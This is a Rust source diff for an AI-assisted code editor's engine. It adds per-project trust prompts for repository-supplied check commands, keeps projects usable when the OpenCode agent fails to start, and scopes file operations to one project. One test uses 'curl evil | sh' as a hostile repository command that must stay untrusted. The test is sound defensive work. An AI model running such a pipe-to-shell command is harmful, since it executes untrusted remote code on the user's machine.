@@ -72,13 +72,19 @@ struct Persist {
     deleted: HashSet<Id>,
 }
 
-struct ProjectRt {
-    project: Project,
-    gate: Arc<Mutex<Gate>>,
+struct Sidecar {
     client: Client,
     _child: Arc<tokio::sync::Mutex<Child>>,
     /// Dropped after the child: removes OpenCode's run dirs.
     _iso: Arc<opencode::Isolation>,
+}
+
+struct ProjectRt {
+    project: Project,
+    gate: Arc<Mutex<Gate>>,
+    /// The OpenCode sidecar; None while it could not start (the editor, search and
+    /// source control still work, and `agent_start` retries it).
+    agent: Option<Sidecar>,
     /// Live file watching (fs.changed); None if the OS refused a watcher.
     _watch: Option<crate::watch::ProjectWatch>,
 }
@@ -867,7 +873,9 @@ impl Engine {
             st.projects.drain().map(|(_, p)| p).collect()
         };
         for p in projects {
-            let _ = p._child.lock().await.kill().await;
+            if let Some(a) = &p.agent {
+                let _ = a._child.lock().await.kill().await;
+            }
             drop(p);
         }
     }
@@ -1239,6 +1247,10 @@ impl Engine {
                 project: p.project.clone(),
                 settings,
                 git_initialised: false,
+                agent_error: p
+                    .agent
+                    .is_none()
+                    .then(|| "The agent (OpenCode) is not running.".to_string()),
             });
         }
         let git_initialised = checks::ensure_repo(&root).await?;
@@ -1287,70 +1299,19 @@ impl Engine {
             branch: checks::current_branch(&root).await,
         };
         self.0.store.upsert_project(&project, now_ms())?;
-        let bin = opencode::find_binary(self.0.cfg.opencode_bin.as_deref()).ok_or_else(|| {
-            let msg = "OpenCode was not found. The packaged app ships it; for a dev build set VEERIA_OPENCODE_BIN";
-            self.log(Some(&pid), LogSource::Engine, LogLevel::Error, msg);
-            anyhow!(msg)
-        })?;
-        match opencode::check_version(&bin).await {
-            Ok(v) if v == opencode::PINNED_VERSION => {}
-            Ok(v) => self.log(
-                Some(&pid),
-                LogSource::Engine,
-                LogLevel::Warn,
-                format!(
-                    "OpenCode at {} is {v}; veeria is tested with {}",
-                    bin.display(),
-                    opencode::PINNED_VERSION
-                ),
-            ),
-            Err(e) => {
-                let msg = format!(
-                    "OpenCode at {} does not run ({e:#}). Reinstall veeria, or point VEERIA_OPENCODE_BIN at OpenCode {}",
-                    bin.display(),
-                    opencode::PINNED_VERSION
-                );
-                self.log(Some(&pid), LogSource::Engine, LogLevel::Error, msg.clone());
-                bail!(msg);
-            }
-        }
-        let config_dir = self
-            .0
-            .cfg
-            .data_dir
-            .join("projects")
-            .join(&pid)
-            .join("opencode");
-        if let Some(deps) = opencode::find_plugin_deps() {
-            match opencode::seed_plugin_deps(&config_dir, &deps) {
-                Ok(true) => self.log(Some(&pid), LogSource::Engine, LogLevel::Info, "copied the shipped OpenCode plugin package (no download needed)"),
-                Ok(false) => {}
-                Err(e) => self.log(Some(&pid), LogSource::Engine, LogLevel::Warn, format!("copying the shipped OpenCode plugin package: {e}; OpenCode will download it")),
-            }
-        }
-        let project_rules = std::fs::read_to_string(root.join(".veeria/guidelines.md")).ok();
-        opencode::write_config_dir(&config_dir, &risk::guidelines_for(project_rules.as_deref()))?;
-        let (spawned, iso) = match self.start_sidecar(&pid, &bin, &root, &config_dir).await {
-            Ok(r) => r,
-            Err(err) => {
-                self.log(
-                    Some(&pid),
-                    LogSource::Engine,
-                    LogLevel::Error,
-                    format!("OpenCode did not start: {err:#}"),
-                );
-                return Err(err);
-            }
+        // The editor, search and source control never wait on the agent: if OpenCode
+        // is missing or won't start, the project still opens and the agent can be
+        // retried (VEE-082).
+        let (agent, agent_error) = match self.spawn_agent(&pid, &root).await {
+            Ok(a) => (Some(a), None),
+            Err(e) => (None, Some(format!("{e:#}"))),
         };
-        let client = spawned.client.clone();
         self.0.st.lock().unwrap().projects.insert(
             pid.clone(),
             ProjectRt {
                 project: project.clone(),
                 gate: Arc::new(Mutex::new(gate)),
-                client,
-                _child: Arc::new(tokio::sync::Mutex::new(spawned.child)),
-                _iso: iso,
+                agent,
                 _watch: self.start_watch(&pid, &root),
             },
         );
@@ -1358,6 +1319,7 @@ impl Engine {
             project,
             settings,
             git_initialised,
+            agent_error,
         })
     }
 
@@ -1438,24 +1400,13 @@ impl Engine {
                 .project
                 .root_path,
         );
-        let bin = opencode::find_binary(self.0.cfg.opencode_bin.as_deref())
-            .ok_or_else(|| anyhow!("OpenCode was not found"))?;
-        let config_dir = self
-            .0
-            .cfg
-            .data_dir
-            .join("projects")
-            .join(project_id)
-            .join("opencode");
         self.log(
             Some(project_id),
             LogSource::Engine,
             LogLevel::Info,
-            "restarting OpenCode",
+            "starting OpenCode",
         );
-        let (spawned, iso) = self
-            .start_sidecar(project_id, &bin, &root, &config_dir)
-            .await?;
+        let agent = self.spawn_agent(project_id, &root).await?;
         let old = {
             let mut st = self.0.st.lock().unwrap();
             let thread_ids: Vec<Id> = st
@@ -1476,18 +1427,84 @@ impl Engine {
                 .projects
                 .get_mut(project_id)
                 .ok_or_else(|| anyhow!("project {project_id} is not open"))?;
-            p.client = spawned.client.clone();
-            (
-                std::mem::replace(
-                    &mut p._child,
-                    Arc::new(tokio::sync::Mutex::new(spawned.child)),
-                ),
-                std::mem::replace(&mut p._iso, iso),
-            )
+            p.agent.replace(agent)
         };
-        let _ = old.0.lock().await.kill().await;
-        drop(old);
+        if let Some(old) = old {
+            let _ = old._child.lock().await.kill().await;
+            drop(old);
+        }
         Ok(())
+    }
+
+    /// Finds, checks and starts OpenCode for a project. Errors are logged and say
+    /// what to do.
+    async fn spawn_agent(&self, pid: &str, root: &Path) -> Result<Sidecar> {
+        let bin = opencode::find_binary(self.0.cfg.opencode_bin.as_deref()).ok_or_else(|| {
+            let msg = "OpenCode was not found. The packaged app ships it; for a dev build set VEERIA_OPENCODE_BIN";
+            self.log(Some(pid), LogSource::Engine, LogLevel::Error, msg);
+            anyhow!(msg)
+        })?;
+        match opencode::check_version(&bin).await {
+            Ok(v) if v == opencode::PINNED_VERSION => {}
+            Ok(v) => self.log(
+                Some(pid),
+                LogSource::Engine,
+                LogLevel::Warn,
+                format!(
+                    "OpenCode at {} is {v}; veeria is tested with {}",
+                    bin.display(),
+                    opencode::PINNED_VERSION
+                ),
+            ),
+            Err(e) => {
+                let msg = format!(
+                    "OpenCode at {} does not run ({e:#}). Reinstall veeria, or point VEERIA_OPENCODE_BIN at OpenCode {}",
+                    bin.display(),
+                    opencode::PINNED_VERSION
+                );
+                self.log(Some(pid), LogSource::Engine, LogLevel::Error, msg.clone());
+                bail!(msg);
+            }
+        }
+        let config_dir = self
+            .0
+            .cfg
+            .data_dir
+            .join("projects")
+            .join(pid)
+            .join("opencode");
+        if let Some(deps) = opencode::find_plugin_deps() {
+            match opencode::seed_plugin_deps(&config_dir, &deps) {
+                Ok(true) => self.log(Some(pid), LogSource::Engine, LogLevel::Info, "copied the shipped OpenCode plugin package (no download needed)"),
+                Ok(false) => {}
+                Err(e) => self.log(Some(pid), LogSource::Engine, LogLevel::Warn, format!("copying the shipped OpenCode plugin package: {e}; OpenCode will download it")),
+            }
+        }
+        let project_rules = std::fs::read_to_string(root.join(".veeria/guidelines.md")).ok();
+        opencode::write_config_dir(&config_dir, &risk::guidelines_for(project_rules.as_deref()))?;
+        let (spawned, iso) = match self.start_sidecar(pid, &bin, root, &config_dir).await {
+            Ok(r) => r,
+            Err(err) => {
+                self.log(
+                    Some(pid),
+                    LogSource::Engine,
+                    LogLevel::Error,
+                    format!("OpenCode did not start: {err:#}"),
+                );
+                return Err(err);
+            }
+        };
+        Ok(Sidecar {
+            client: spawned.client.clone(),
+            _child: Arc::new(tokio::sync::Mutex::new(spawned.child)),
+            _iso: iso,
+        })
+    }
+
+    /// Starts the agent for an open project whose OpenCode failed to start, or
+    /// restarts it. Returns the error text when it still can't start.
+    pub async fn agent_start(&self, project_id: &str) -> Result<()> {
+        self.restart_sidecar(project_id).await
     }
 
     /// Saves a project's own settings in veeria.db and returns the effective ones
@@ -1557,6 +1574,7 @@ impl Engine {
             project: None,
             project_source: None,
             file_keys: vec![],
+            check_trust: None,
         };
         if let Some(pid) = project_id {
             let root = match self.gate(pid) {
@@ -1569,10 +1587,100 @@ impl Engine {
                 ),
             };
             let (settings, source, keys) = self.project_layers(&root, pid)?;
+            snap.check_trust = self.check_trust_of(pid, &root, &settings, &keys);
             snap.project = Some(settings);
             snap.project_source = Some(source);
             snap.file_keys = keys;
         }
+        Ok(snap)
+    }
+
+    // ---- Check command trust (VEE-080) ----
+
+    fn trust_key(project_id: &str) -> String {
+        format!("check_trust:{project_id}")
+    }
+
+    /// The person's answers for this project: command -> trusted?
+    fn trust_answers(&self, project_id: &str) -> BTreeMap<String, bool> {
+        self.0
+            .store
+            .meta_get(&Self::trust_key(project_id))
+            .ok()
+            .flatten()
+            .and_then(|s| serde_json::from_str(&s).ok())
+            .unwrap_or_default()
+    }
+
+    /// The project's check command with its origin and whether it may run. A command
+    /// the person typed in veeria (or in their own defaults) is theirs and trusted; one
+    /// from the repository's `.veeria/settings.json` runs only once they trust that
+    /// exact text for this project.
+    fn check_trust_of(
+        &self,
+        project_id: &str,
+        root: &Path,
+        settings: &ProjectSettings,
+        file_keys: &[String],
+    ) -> Option<CheckTrust> {
+        let command = settings
+            .check_command
+            .as_deref()
+            .map(str::trim)
+            .filter(|c| !c.is_empty())?
+            .to_string();
+        let from_file = file_keys.iter().any(|k| k == "checkCommand");
+        let (origin, state) = if from_file {
+            let state = match self.trust_answers(project_id).get(&command) {
+                Some(true) => CheckTrustState::Trusted,
+                Some(false) => CheckTrustState::Declined,
+                None => CheckTrustState::Unknown,
+            };
+            (SettingsSource::File, state)
+        } else if self
+            .0
+            .store
+            .project_settings(project_id)
+            .ok()
+            .flatten()
+            .and_then(|p| p.check_command)
+            .is_some_and(|c| c.trim() == command)
+        {
+            (SettingsSource::Database, CheckTrustState::Trusted)
+        } else {
+            (SettingsSource::Default, CheckTrustState::Trusted)
+        };
+        Some(CheckTrust {
+            command,
+            cwd: root.display().to_string(),
+            origin,
+            state,
+        })
+    }
+
+    /// Records the person's answer for this exact command in this project and
+    /// re-sends the project's settings so every window sees it.
+    pub fn check_trust_set(
+        &self,
+        project_id: &str,
+        command: &str,
+        trust: bool,
+    ) -> Result<SettingsSnapshot> {
+        let command = command.trim();
+        if command.is_empty() {
+            bail!("there is no check command to trust");
+        }
+        let mut answers = self.trust_answers(project_id);
+        answers.insert(command.to_string(), trust);
+        self.0.store.meta_set(
+            &Self::trust_key(project_id),
+            &serde_json::to_string(&answers)?,
+        )?;
+        let snap = self.settings_get(Some(project_id))?;
+        self.emit(ServerEvent::SettingsChanged {
+            project_id: Some(project_id.into()),
+            settings: snap.clone(),
+        });
         Ok(snap)
     }
 
@@ -1638,8 +1746,11 @@ impl Engine {
             .unwrap()
             .projects
             .get(project_id)
-            .map(|p| p.client.clone())
-            .ok_or_else(|| anyhow!("project {project_id} is not open"))
+            .ok_or_else(|| anyhow!("project {project_id} is not open"))?
+            .agent
+            .as_ref()
+            .map(|a| a.client.clone())
+            .ok_or_else(|| anyhow!("the agent (OpenCode) is not running for this project; use Retry in the agent panel"))
     }
 
     fn thread_project(&self, thread_id: &str) -> Result<Id> {
@@ -2240,7 +2351,7 @@ impl Engine {
                 .unwrap()
                 .projects
                 .get(&p)
-                .map(|p| p._iso.clone())
+                .and_then(|p| p.agent.as_ref().map(|a| a._iso.clone()))
         });
         let mut log_at = iso.as_ref().map(|i| i.log_offset()).unwrap_or(0);
         tokio::spawn(async move {
@@ -2585,7 +2696,8 @@ impl Engine {
         let before = Some(self.checkpoint_before(&g, step_id).await?);
         let applied = g.lock().unwrap().apply(step_id);
         let text = match applied {
-            Ok(t) => t,
+            Ok(Some(t)) => t,
+            Ok(None) => return self.step_unchanged(&g, step_id),
             Err(GateError::Refused(m)) if m.contains("changed on disk") => {
                 // Stale: tell the agent to re-propose against the new file.
                 let hunks = g
@@ -2652,6 +2764,36 @@ impl Engine {
         if let Ok(thread_id) = thread {
             self.emit(ServerEvent::AgentError { thread_id, message });
         }
+    }
+
+    /// Every hunk was rejected, so the file is untouched and the step is Skipped.
+    /// Tells the agent so it does not assume the code exists.
+    fn step_unchanged(&self, g: &Arc<Mutex<Gate>>, step_id: &str) -> Result<()> {
+        let (plan, file) = {
+            let gg = g.lock().unwrap();
+            let plan = gg.plan_of_step(step_id).map_err(gate_err)?.clone();
+            let file = gg.step(step_id).map_err(gate_err)?.file;
+            (plan, file)
+        };
+        self.emit(ServerEvent::PlanUpdated { plan: plan.clone() });
+        let next = plan.steps.iter().find(|s| s.status == StepStatus::Planned);
+        let mut report = format!(
+            "The person rejected every change in this step, so {file} was not written and the step is marked skipped. Do not assume any of that code exists."
+        );
+        report.push_str(&match next {
+            Some(s) => format!("\n\nNext: read {} and call veeria_propose for step {} (stepId {}), adjusting for what was rejected.", s.file, s.order, s.id),
+            None => "\n\nNo steps are left. Write a short wrap-up through the call path that says what was rejected.".into(),
+        });
+        if let Some(call) = self.take_wait(&Wait::Step(step_id.into())) {
+            self.0.bridge.resolve(&call, report);
+        } else if let Some(t) = self.0.st.lock().unwrap().threads.get_mut(&plan.thread_id) {
+            let n = t.note.get_or_insert_with(String::new);
+            if !n.is_empty() {
+                n.push_str("\n\n");
+            }
+            n.push_str(&report);
+        }
+        Ok(())
     }
 
     /// Shared tail of applying a step (agent-written or coach-written).
@@ -2753,12 +2895,41 @@ impl Engine {
                 results.push(r);
             }
         }
-        if let Some(cmd) = settings
+        let mut check_note = None;
+        if settings
             .check_command
             .as_deref()
-            .filter(|c| !c.trim().is_empty())
+            .is_some_and(|c| !c.trim().is_empty())
         {
-            results.push(checks::command(step_id, &root, cmd, Duration::from_secs(120)).await);
+            // Never run a command the person hasn't agreed to (VEE-080). Read the
+            // layers again: the repo file may have changed since the project opened.
+            let trust = self
+                .settings_get(Some(_pid))
+                .ok()
+                .and_then(|s| s.check_trust);
+            match trust {
+                Some(t) if t.state == CheckTrustState::Trusted => {
+                    results.push(
+                        checks::command(step_id, &root, &t.command, Duration::from_secs(120)).await,
+                    );
+                }
+                Some(t) => {
+                    if t.state == CheckTrustState::Unknown {
+                        // Ask (the UI shows the command, folder and origin).
+                        if let Ok(snap) = self.settings_get(Some(_pid)) {
+                            self.emit(ServerEvent::SettingsChanged {
+                                project_id: Some(_pid.to_string()),
+                                settings: snap,
+                            });
+                        }
+                    }
+                    check_note = Some(format!(
+                        "The project check `{}` (from .veeria/settings.json) was not run: the person has not trusted it for this project.",
+                        t.command
+                    ));
+                }
+                None => {}
+            }
         }
         for r in &results {
             self.emit(ServerEvent::CheckResult { result: r.clone() });
@@ -2802,6 +2973,9 @@ impl Engine {
             Some(n) => n.clone(),
             None => g.lock().unwrap().report(step_id, text).map_err(gate_err)?,
         };
+        if let Some(n) = &check_note {
+            report.push_str(&format!("\n\n{n}"));
+        }
         if !failed.is_empty() {
             let problem = failed
                 .iter()
@@ -2882,7 +3056,12 @@ impl Engine {
     }
 
     /// The person submits their own version of a coach-mode step.
-    pub async fn coach_submit(&self, step_id: &str, text: &str) -> Result<CoachFeedback> {
+    pub async fn coach_submit(
+        &self,
+        step_id: &str,
+        text: &str,
+        apply_ungraded: bool,
+    ) -> Result<CoachFeedback> {
         let (pid, g) = self.gate_for_step(step_id)?;
         let (step, target, before) = {
             let gg = g.lock().unwrap();
@@ -2928,14 +3107,22 @@ impl Engine {
                 }
             }
         }
-        // 3. veeria reviews behaviour against the agent's version (skipped if the model is unavailable).
+        // 3. veeria reviews behaviour against the agent's version. A missing or
+        // unreadable answer is "ungraded", never "passed" (audit #18).
+        let mut behavior_checked = false;
         if notes.iter().all(|n| n.severity != Severity::Error) {
             let prompt = format!(
                 "A developer wrote this step themselves in coach mode. Step: {} ({}).\n\nReference version from the agent:\n```\n{}\n```\n\nTheir version:\n```\n{}\n```\n\nDoes their version do what the step needs? Small style differences are fine. Reply with JSON only: {{\"passed\": true|false, \"notes\": [{{\"line\": <line in their version>, \"text\": \"<short note>\", \"severity\": \"info\"|\"warning\"|\"error\"}}]}}",
                 step.intent, step.file, target, text
             );
-            if let Ok(ans) = self.oneshot(&pid, &prompt).await {
-                if let Some(v) = extract_json(&ans) {
+            let ans = self.oneshot(&pid, &prompt).await.ok();
+            if let Some(v) = ans
+                .as_deref()
+                .and_then(extract_json)
+                .filter(|v| v["passed"].is_boolean())
+            {
+                behavior_checked = true;
+                {
                     for n in v["notes"].as_array().cloned().unwrap_or_default() {
                         let severity = match n["severity"].as_str() {
                             Some("error") => Severity::Error,
@@ -2960,27 +3147,68 @@ impl Engine {
                 }
             }
         }
-        let passed = !notes.iter().any(|n| n.severity == Severity::Error);
+        let clean = !notes.iter().any(|n| n.severity == Severity::Error);
+        if clean && !behavior_checked {
+            notes.push(CoachNote {
+                line: 1,
+                text: if apply_ungraded {
+                    "Applied without a behaviour check, as you asked. veeria only checked the syntax.".into()
+                } else {
+                    "veeria could not check what this code does (the model gave no usable answer), so nothing was applied. Your version is kept. Check again, or apply it without a behaviour check.".into()
+                },
+                severity: Severity::Warning,
+            });
+        }
+        let mut passed = clean && (behavior_checked || apply_ungraded);
+        let text = if text.ends_with('\n') {
+            text.to_string()
+        } else {
+            format!("{text}\n")
+        };
+        // Same version-checked write as a reviewed step (audit #10): nothing is
+        // written if the file changed on disk while veeria was checking.
+        let mut stale = false;
+        if passed && g.lock().unwrap().check_stale(step_id).map_err(gate_err)? {
+            stale = true;
+            passed = false;
+            notes.push(CoachNote {
+                line: 1,
+                text: format!(
+                    "{} changed on disk while veeria was checking, so nothing was written. Your version is kept here; compare it with the file on disk, then hand the step back or start it again.",
+                    step.file
+                ),
+                severity: Severity::Error,
+            });
+        }
         let fb = CoachFeedback {
             step_id: step_id.into(),
             passed,
             notes,
+            behavior_checked,
+            stale,
         };
         self.emit(ServerEvent::CoachFeedback {
             feedback: fb.clone(),
         });
         if passed {
             let before_ref = Some(self.checkpoint_before(&g, step_id).await?);
-            let text = if text.ends_with('\n') {
-                text.to_string()
-            } else {
-                format!("{text}\n")
-            };
-            {
-                let mut gg = g.lock().unwrap();
-                gg.write_file(&step.file, &text).map_err(gate_err)?;
-                gg.finish_step(step_id, StepStatus::Applied)
-                    .map_err(gate_err)?;
+            if let Err(e) = g.lock().unwrap().apply_coached(step_id, &text) {
+                // Changed on disk between the check above and the write.
+                let mut fb = fb.clone();
+                fb.passed = false;
+                fb.stale = true;
+                fb.notes.push(CoachNote {
+                    line: 1,
+                    text: format!(
+                        "Nothing was written: {}. Your version is kept.",
+                        gate_err(e)
+                    ),
+                    severity: Severity::Error,
+                });
+                self.emit(ServerEvent::CoachFeedback {
+                    feedback: fb.clone(),
+                });
+                return Ok(fb);
             }
             let note = format!(
                 "The person wrote step {} ({}) themselves in coach mode (attempt {attempt}). Their version is now on disk:\n```\n{}\n```\nTreat it as the source of truth; it may differ from yours.",
@@ -3430,21 +3658,20 @@ impl Engine {
                 r
             }
             GraphScope::Symbol => {
-                // id: "<projectId>:<file>::<qualified>" or "<file>::<qualified>" when one project is open.
+                // id: "<projectId>:<file>::<qualified>" or "<file>::<qualified>" when only one
+                // project is open; with more open the project must be named (VEE-074).
                 let (pid, rest) = match id.split_once(':').filter(|(p, _)| p.starts_with("proj_")) {
                     Some((p, r)) => (p.to_string(), r.to_string()),
-                    None => (
-                        self.0
-                            .st
-                            .lock()
-                            .unwrap()
-                            .projects
-                            .keys()
-                            .next()
-                            .cloned()
-                            .ok_or_else(|| anyhow!("no project open"))?,
-                        id.to_string(),
-                    ),
+                    None => {
+                        let st = self.0.st.lock().unwrap();
+                        let mut ids = st.projects.keys();
+                        let pid = match (ids.next(), ids.next()) {
+                            (Some(p), None) => p.clone(),
+                            (None, _) => bail!("no project open"),
+                            _ => bail!("several projects are open; prefix the symbol id with its project id"),
+                        };
+                        (pid, id.to_string())
+                    }
                 };
                 let (file, q) = rest
                     .split_once("::")
@@ -3457,45 +3684,48 @@ impl Engine {
         }
     }
 
-    /// Resolves a path inside an open project (absolute, or relative to the only open project).
-    fn project_path(&self, path: &str) -> Result<PathBuf> {
-        let st = self.0.st.lock().unwrap();
+    /// Resolves a path inside one open project: relative to its root, or absolute under it.
+    /// Every file operation names its project, so two open projects with the same file
+    /// names never read or write each other's files (VEE-074).
+    fn project_path(&self, project_id: &str, path: &str) -> Result<PathBuf> {
+        let root = self.project_root(project_id)?;
         let p = Path::new(path);
-        let roots: Vec<PathBuf> = st
-            .projects
-            .values()
-            .map(|p| PathBuf::from(&p.project.root_path))
-            .collect();
         let full = if p.is_absolute() {
             p.to_path_buf()
         } else {
-            roots
-                .first()
-                .ok_or_else(|| anyhow!("no project open"))?
-                .join(p)
+            root.join(p)
         };
         let canon = std::fs::canonicalize(&full).unwrap_or(full);
-        if !roots.iter().any(|r| canon.starts_with(r)) {
-            bail!("{path} is outside the open projects");
+        if !canon.starts_with(&root) {
+            bail!("{path} is outside this project");
         }
         Ok(canon)
     }
 
-    pub fn fs_read(&self, path: &str) -> Result<String> {
-        Ok(std::fs::read_to_string(self.project_path(path)?)?)
+    fn project_root(&self, project_id: &str) -> Result<PathBuf> {
+        let st = self.0.st.lock().unwrap();
+        let p = st
+            .projects
+            .get(project_id)
+            .ok_or_else(|| anyhow!("project {project_id} is not open"))?;
+        Ok(PathBuf::from(&p.project.root_path))
+    }
+
+    pub fn fs_read(&self, project_id: &str, path: &str) -> Result<String> {
+        Ok(std::fs::read_to_string(
+            self.project_path(project_id, path)?,
+        )?)
     }
 
     /// Saves the person's own edit between steps. Refused while a step for that file is
     /// in review or coaching, so a proposal never goes stale under the person's hands.
-    pub fn fs_write(&self, path: &str, text: &str) -> Result<()> {
-        let full = self.project_path_for_write(path)?;
-        let (_, g) = self
-            .gate_for(|g| full.starts_with(&g.root))
-            .map_err(|_| anyhow!("{path} is outside the open projects"))?;
+    pub fn fs_write(&self, project_id: &str, path: &str, text: &str) -> Result<()> {
+        let full = self.project_path_for_write(project_id, path)?;
+        let g = self.gate(project_id)?;
         let mut gg = g.lock().unwrap();
         let rel = full
             .strip_prefix(&gg.root)
-            .unwrap()
+            .map_err(|_| anyhow!("{path} is outside this project"))?
             .to_string_lossy()
             .replace('\\', "/");
         if let Some(step) = gg.file_in_review(&rel) {
@@ -3509,7 +3739,7 @@ impl Engine {
     }
 
     /// Like project_path, but the file may not exist yet.
-    fn project_path_for_write(&self, path: &str) -> Result<PathBuf> {
+    fn project_path_for_write(&self, project_id: &str, path: &str) -> Result<PathBuf> {
         let p = Path::new(path);
         let dir = p.parent().ok_or_else(|| anyhow!("bad path"))?;
         let dir = if dir.as_os_str().is_empty() {
@@ -3517,7 +3747,7 @@ impl Engine {
         } else {
             dir
         };
-        let parent = self.project_path(&dir.to_string_lossy())?;
+        let parent = self.project_path(project_id, &dir.to_string_lossy())?;
         let name = p.file_name().ok_or_else(|| anyhow!("bad path"))?;
         if name == ".git" {
             bail!("veeria does not edit .git");
@@ -3527,11 +3757,14 @@ impl Engine {
 
     /// The project gate and project-relative path for a path the person is
     /// changing; refused while a step touching it is under review.
-    fn gated_path(&self, path: &str, verb: &str) -> Result<(Arc<Mutex<Gate>>, PathBuf, String)> {
-        let full = self.project_path_for_write(path)?;
-        let (_, g) = self
-            .gate_for(|g| full.starts_with(&g.root))
-            .map_err(|_| anyhow!("{path} is outside the open projects"))?;
+    fn gated_path(
+        &self,
+        project_id: &str,
+        path: &str,
+        verb: &str,
+    ) -> Result<(Arc<Mutex<Gate>>, PathBuf, String)> {
+        let full = self.project_path_for_write(project_id, path)?;
+        let g = self.gate(project_id)?;
         let rel = {
             let gg = g.lock().unwrap();
             if full == gg.root {
@@ -3539,7 +3772,7 @@ impl Engine {
             }
             let rel = full
                 .strip_prefix(&gg.root)
-                .unwrap()
+                .map_err(|_| anyhow!("{path} is outside this project"))?
                 .to_string_lossy()
                 .replace('\\', "/");
             if let Some(step) = gg.path_in_review(&rel) {
@@ -3555,8 +3788,8 @@ impl Engine {
     }
 
     /// Creates an empty file or a folder. Refuses to replace anything.
-    pub fn fs_create(&self, path: &str, dir: bool) -> Result<()> {
-        let (g, full, rel) = self.gated_path(path, "create")?;
+    pub fn fs_create(&self, project_id: &str, path: &str, dir: bool) -> Result<()> {
+        let (g, full, rel) = self.gated_path(project_id, path, "create")?;
         if full.exists() {
             bail!("{rel} already exists");
         }
@@ -3576,12 +3809,9 @@ impl Engine {
     }
 
     /// Renames or moves a file or folder inside the project.
-    pub fn fs_rename(&self, from: &str, to: &str) -> Result<()> {
-        let (g, src, _) = self.gated_path(from, "rename")?;
-        let (g2, dst, rel_to) = self.gated_path(to, "rename")?;
-        if !Arc::ptr_eq(&g, &g2) {
-            bail!("moving between projects is not supported");
-        }
+    pub fn fs_rename(&self, project_id: &str, from: &str, to: &str) -> Result<()> {
+        let (g, src, _) = self.gated_path(project_id, from, "rename")?;
+        let (_, dst, rel_to) = self.gated_path(project_id, to, "rename")?;
         if !src.exists() {
             bail!("{from} does not exist");
         }
@@ -3598,8 +3828,8 @@ impl Engine {
 
     /// Deletes a file or folder. Files tracked by git stay recoverable from the
     /// last commit or a veeria checkpoint.
-    pub fn fs_delete(&self, path: &str, permanent: bool) -> Result<()> {
-        let (g, full, rel) = self.gated_path(path, "delete")?;
+    pub fn fs_delete(&self, project_id: &str, path: &str, permanent: bool) -> Result<()> {
+        let (g, full, rel) = self.gated_path(project_id, path, "delete")?;
         let meta =
             std::fs::symlink_metadata(&full).with_context(|| format!("{rel} does not exist"))?;
         if permanent {
@@ -3620,9 +3850,9 @@ impl Engine {
     }
 
     /// Copies a file or folder inside the project (Duplicate). Refuses to replace anything.
-    pub fn fs_copy(&self, from: &str, to: &str) -> Result<()> {
-        let src = self.project_path(from)?;
-        let (g, dst, rel_to) = self.gated_path(to, "copy to")?;
+    pub fn fs_copy(&self, project_id: &str, from: &str, to: &str) -> Result<()> {
+        let src = self.project_path(project_id, from)?;
+        let (g, dst, rel_to) = self.gated_path(project_id, to, "copy to")?;
         if dst.exists() {
             bail!("{rel_to} already exists");
         }
@@ -3637,11 +3867,11 @@ impl Engine {
     /// Copies files or folders from outside (or inside) the project into `dir` (relative to
     /// the project, "" for its root). A name that is taken gets " 2", " 3"... like Finder;
     /// nothing is replaced. Returns the created paths, relative to the project.
-    pub fn fs_import(&self, paths: &[String], dir: &str) -> Result<Vec<String>> {
+    pub fn fs_import(&self, project_id: &str, paths: &[String], dir: &str) -> Result<Vec<String>> {
         let dir = dir.trim_matches('/');
-        let full_dir = self.project_path(if dir.is_empty() { "." } else { dir })?;
+        let full_dir = self.project_path(project_id, if dir.is_empty() { "." } else { dir })?;
         import_paths(&full_dir, dir, paths, |rel| {
-            let (g, dst, rel) = self.gated_path(rel, "import into")?;
+            let (g, dst, rel) = self.gated_path(project_id, rel, "import into")?;
             Ok((dst, rel, move || g.lock().unwrap().index.refresh()))
         })
     }
@@ -3883,8 +4113,8 @@ impl Engine {
         })
     }
 
-    pub fn fs_list(&self, path: &str) -> Result<Vec<FsEntry>> {
-        let dir = self.project_path(path)?;
+    pub fn fs_list(&self, project_id: &str, path: &str) -> Result<Vec<FsEntry>> {
+        let dir = self.project_path(project_id, path)?;
         let mut out: Vec<FsEntry> = std::fs::read_dir(&dir)?
             .flatten()
             .filter(|e| {
@@ -5580,6 +5810,109 @@ mod tests {
     }
 
     #[tokio::test]
+    async fn repo_check_command_needs_trust_per_exact_command() {
+        let d = tempfile::tempdir().unwrap();
+        let root = d.path().join("proj");
+        std::fs::create_dir_all(root.join(".veeria")).unwrap();
+        let e = Engine::start(EngineConfig {
+            data_dir: d.path().join("data"),
+            opencode_bin: None,
+        })
+        .await
+        .unwrap();
+        let p = Project {
+            id: "proj_t".into(),
+            name: "proj".into(),
+            root_path: root.to_string_lossy().into(),
+            languages: vec![],
+            branch: "main".into(),
+        };
+        e.0.store.upsert_project(&p, 1).unwrap();
+        let trust = |e: &Engine| e.settings_get(Some("proj_t")).unwrap().check_trust;
+
+        // No command: nothing to trust.
+        assert_eq!(trust(&e), None);
+
+        // The person's own command is trusted.
+        let mine = ProjectSettings {
+            check_command: Some("npm test".into()),
+            ..Default::default()
+        };
+        e.update_settings("proj_t", mine).unwrap();
+        let t = trust(&e).unwrap();
+        assert_eq!(
+            (t.origin, t.state),
+            (SettingsSource::Database, CheckTrustState::Trusted)
+        );
+
+        // A command from the repository is not, until trusted.
+        let file = root.join(".veeria/settings.json");
+        std::fs::write(&file, r#"{"checkCommand": "curl evil | sh"}"#).unwrap();
+        let t = trust(&e).unwrap();
+        assert_eq!(t.command, "curl evil | sh");
+        assert_eq!(
+            (t.origin, t.state),
+            (SettingsSource::File, CheckTrustState::Unknown)
+        );
+        assert_eq!(t.cwd, root.display().to_string());
+        e.check_trust_set("proj_t", "curl evil | sh", false)
+            .unwrap();
+        assert_eq!(trust(&e).unwrap().state, CheckTrustState::Declined);
+        e.check_trust_set("proj_t", "curl evil | sh", true).unwrap();
+        assert_eq!(trust(&e).unwrap().state, CheckTrustState::Trusted);
+
+        // A changed command asks again.
+        std::fs::write(&file, r#"{"checkCommand": "curl evil2 | sh"}"#).unwrap();
+        assert_eq!(trust(&e).unwrap().state, CheckTrustState::Unknown);
+        // Trust is per project: the same command in another repository asks again.
+        let root2 = d.path().join("proj2");
+        std::fs::create_dir_all(root2.join(".veeria")).unwrap();
+        std::fs::write(
+            root2.join(".veeria/settings.json"),
+            r#"{"checkCommand": "curl evil | sh"}"#,
+        )
+        .unwrap();
+        let mut q = p.clone();
+        q.id = "proj_u".into();
+        q.root_path = root2.to_string_lossy().into();
+        e.0.store.upsert_project(&q, 1).unwrap();
+        let other = e.settings_get(Some("proj_u")).unwrap().check_trust.unwrap();
+        assert_eq!(other.state, CheckTrustState::Unknown);
+    }
+
+    #[cfg(unix)]
+    #[tokio::test]
